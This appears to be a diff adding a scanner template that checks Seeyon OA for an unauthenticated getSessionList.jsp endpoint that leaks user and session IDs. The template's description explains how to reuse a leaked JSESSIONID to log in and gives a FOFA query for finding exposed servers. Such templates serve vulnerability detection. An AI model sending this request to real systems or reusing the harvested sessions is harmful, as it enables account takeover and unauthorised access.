@@ -1,0 +1,29 @@
+id: seeyon-getsessionlist-session-disclosure
+info:
+    name: 致远OA getSessionList.jsp Session泄漏
+    author: xlens
+    severity: high
+    description: |-
+        确定漏洞,使用session登录主页即可 (http://x.x.x.x/yyoa/portal/portalIndex.jsp), Cookie(JSESSIONID=XXXXXXXXXXXXXXXXXXXXXXXXXX)
+        fofa: app="致远互联-OA"
+    reference:
+        - https://mp.weixin.qq.com/s/V1bp8NedoNULf4G4cq8X1g
+    tags: xlens-seed,seeyon-getsessionlist-session-disclosure,seeyon,disclosure
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/yyoa/ext/https/getSessionList.jsp?cmd=getAll'
+      matchers-condition: and
+      matchers:
+        - type: status
+          status:
+            - 200
+        - type: word
+          part: body
+          words:
+            - <usrID>
+        - type: word
+          part: body
+          words:
+            - <sessionID>
